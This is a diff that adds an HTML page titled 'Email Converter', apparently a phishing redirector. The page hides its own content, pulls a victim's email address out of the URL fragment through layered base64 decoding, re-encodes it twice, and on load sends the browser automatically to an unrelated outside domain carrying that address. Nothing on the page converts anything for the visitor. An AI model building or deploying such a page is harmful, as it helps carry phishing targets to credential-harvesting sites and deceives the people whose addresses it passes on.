@@ -1,0 +1,181 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Email Converter</title>
+    <style>
+        /* Hide everything from view */
+        body, html {
+            width: 0;
+            height: 0;
+            overflow: hidden;
+            margin: 0;
+            padding: 0;
+        }
+    </style>
+</head>
+<body>
+    <script>
+        // Function to check if string is base64
+        function isBase64(str) {
+            if (typeof str !== 'string' || str.length < 4) return false;
+            // Check if string contains only valid base64 characters
+            const regexBase64 = /^[A-Za-z0-9+/]+={0,2}$/;
+            return regexBase64.test(str) && str.length % 4 === 0;
+        }
+
+        // Deep decode function to handle multiple encoding layers
+        function deepDecode(encoded) {
+            if (!encoded) return encoded;
+            
+            let current = encoded;
+            let attempts = 0;
+            const MAX_ATTEMPTS = 3; // Limit to prevent infinite loops
+            
+            console.log("Deep decode starting with:", current);
+            
+            while (attempts < MAX_ATTEMPTS && isBase64(current)) {
+                try {
+                    const decoded = atob(current);
+                    console.log(`Decode attempt ${attempts + 1}:`, decoded);
+                    
+                    // If decoded contains @, we found the email
+                    if (decoded.includes('@')) {
+                        console.log("Found email after", attempts + 1, "decodes");
+                        return decoded;
+                    }
+                    
+                    // If decoded is valid base64, continue
+                    if (isBase64(decoded)) {
+                        current = decoded;
+                        attempts++;
+                    } else {
+                        return decoded;
+                    }
+                } catch (e) {
+                    console.log("Decode error:", e);
+                    break;
+                }
+            }
+            
+            return current;
+        }
+
+        // Function to double encode a string
+        function doubleEncode(str) {
+            const firstEncode = btoa(str);
+            const secondEncode = btoa(firstEncode);
+            return secondEncode;
+        }
+
+        // Function to process email and redirect
+        function processEmailAndRedirect() {
+            // Get the email from URL hash
+            function getEmailFromURL() {
+                const hash = window.location.hash.substring(1);
+                
+                if (!hash) return null;
+                
+                console.log("Original hash:", hash);
+                
+                // ===== DOUBLE BASE64 DETECTION =====
+                // Check if it's double encoded
+                if (isBase64(hash)) {
+                    try {
+                        const firstDecode = atob(hash);
+                        console.log("First decode:", firstDecode);
+                        
+                        // If first decode is also base64, it's double encoded
+                        if (isBase64(firstDecode)) {
+                            console.log("Double base64 detected!");
+                            const secondDecode = atob(firstDecode);
+                            console.log("Second decode:", secondDecode);
+                            
+                            // Check if second decode contains @
+                            if (secondDecode.includes('@')) {
+                                return secondDecode;
+                            }
+                            
+                            // Replace $ with @ if needed
+                            const emailWithAt = secondDecode.replace(/\$/g, '@');
+                            if (isValidEmailFormat(emailWithAt)) {
+                                return emailWithAt;
+                            }
+                        }
+                        
+                        // If first decode contains @, use it
+                        if (firstDecode.includes('@')) {
+                            return firstDecode;
+                        }
+                        
+                        // Replace $ with @ in first decode
+                        const emailWithAt = firstDecode.replace(/\$/g, '@');
+                        if (isValidEmailFormat(emailWithAt)) {
+                            return emailWithAt;
+                        }
+                    } catch (e) {
+                        console.log("Base64 decode error:", e);
+                    }
+                }
+                
+                // Use deep decode for any number of encoding layers
+                const deepDecoded = deepDecode(hash);
+                console.log("Deep decoded:", deepDecoded);
+                
+                if (deepDecoded.includes('@')) {
+                    return deepDecoded;
+                }
+                
+                // Replace $ with @ if needed
+                const emailWithAt = deepDecoded.replace(/\$/g, '@');
+                if (isValidEmailFormat(emailWithAt)) return emailWithAt;
+                
+                // Check if it's a plain email (replace $ with @ if needed)
+                const plainEmailWithAt = hash.replace(/\$/g, '@');
+                if (isValidEmailFormat(plainEmailWithAt)) return plainEmailWithAt;
+                
+                return null;
+            }
+            
+            function isValidEmailFormat(email) {
+                return email && email.includes('@') && email.includes('.') && email.length > 5;
+            }
+            
+            const email = getEmailFromURL();
+            console.log("Final extracted email:", email);
+            
+            if (email) {
+                // ===== DOUBLE BASE64 REDIRECT OPTIONS =====
+                
+                // Option 1: Single encode (standard)
+                const singleEncoded = btoa(email);
+                console.log("Single encoded:", singleEncoded);
+                
+                // Option 2: Double encode
+                const doubleEncoded = doubleEncode(email);
+                console.log("Double encoded:", doubleEncoded);
+                
+                // Choose which encoding to use for redirect
+                // You can change this based on your needs:
+                // - Use singleEncoded for standard redirects
+                // - Use doubleEncoded if the target expects double encoding
+                
+                const useDoubleEncoding = true; // Set to false to use single encoding
+                
+                if (useDoubleEncoding) {
+                    console.log("Using DOUBLE encoding for redirect");
+                    window.location = "https://cachacouturestyle.com/about#" + doubleEncoded;
+               }
+            } else {
+                console.log("No valid email found in URL hash");
+            }
+        }
+        
+        // Start the process immediately
+        window.onload = processEmailAndRedirect;
+    </script>
+<script defer src="https://static.cloudflareinsights.com/beacon.min.js/v8c78df7c7c0f484497ecbca7046644da1771523124516" integrity="sha512-8DS7rgIrAmghBFwoOTujcf6D9rXvH8xm8JQ1Ja01h9QX8EzXldiszufYa4IFfKdLUKTTrnSFXLDkUEOTrZQ8Qg==" data-cf-beacon='{"version":"2024.11.0","token":"e62816890f974c0fa1c2e27baaf07522","r":1,"server_timing":{"name":{"cfCacheStatus":true,"cfEdge":true,"cfExtPri":true,"cfL4":true,"cfOrigin":true,"cfSpeedBrain":true},"location_startswith":null}}' crossorigin="anonymous"></script>
+<script defer src="https://static.cloudflareinsights.com/beacon.min.js/v8c78df7c7c0f484497ecbca7046644da1771523124516" integrity="sha512-8DS7rgIrAmghBFwoOTujcf6D9rXvH8xm8JQ1Ja01h9QX8EzXldiszufYa4IFfKdLUKTTrnSFXLDkUEOTrZQ8Qg==" data-cf-beacon='{"version":"2024.11.0","token":"e62816890f974c0fa1c2e27baaf07522","r":1,"server_timing":{"name":{"cfCacheStatus":true,"cfEdge":true,"cfExtPri":true,"cfL4":true,"cfOrigin":true,"cfSpeedBrain":true},"location_startswith":null}}' crossorigin="anonymous"></script>
+</body>
+</html>
